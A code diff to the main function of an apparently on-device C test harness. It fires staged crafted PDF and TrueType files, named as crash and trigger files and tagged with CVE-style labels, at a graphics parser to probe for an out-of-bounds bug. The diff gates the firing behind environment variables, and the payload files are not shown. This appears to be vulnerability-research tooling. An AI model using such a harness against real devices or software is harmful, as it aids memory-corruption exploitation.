@@ -275,14 +275,25 @@ int main(void)
     rlinef("cg86950_pure boot");
     stage_payloads();
 
-    fire_round("control_shading_type5_v2.pdf", "round CVE-112611-CTRL-v2");
-    fire_round("crash_shading_type5_v2.pdf", "round CVE-112611-PDF-v2");
-    fire_round("crash_shading_type5.pdf", "round CVE-112611-PDF-v1");
-    fire_round("trigger_cg.pdf", "round CVE-86950-PDF");
-    fire_round("trigger.ttf", "round CVE-86950-TTF");
-    fire_direct_round();
-
-    rline("cg86950_pure DONE (process alive at the end = the OOB did not fire loudly)");
+    /* Controlled firing: the app is stable on a normal tap. Payload rounds
+       only run when asked for from the host:
+         CG_FILE=<name>  fire exactly one staged file
+         CG_SWEEP=1      run the full legacy round set
+       With neither set the app writes an idle line and exits cleanly. */
+    const char *one = getenv("CG_FILE");
+    if (one && *one) {
+        fire_round(one, "round CG_FILE");
+    } else if (getenv("CG_SWEEP")) {
+        fire_round("control_shading_type5_v2.pdf", "round CVE-112611-CTRL-v2");
+        fire_round("crash_shading_type5_v2.pdf", "round CVE-112611-PDF-v2");
+        fire_round("crash_shading_type5.pdf", "round CVE-112611-PDF-v1");
+        fire_round("trigger_cg.pdf", "round CVE-86950-PDF");
+        fire_round("trigger.ttf", "round CVE-86950-TTF");
+        fire_direct_round();
+        rline("cg86950_pure DONE (process alive at the end = the OOB did not fire loudly)");
+    } else {
+        rline("cg86950_pure idle (no CG_FILE / CG_SWEEP) - exiting cleanly");
+    }
     if (g_report) { fflush(g_report); fclose(g_report); g_report = NULL; }
     return 0;
 }
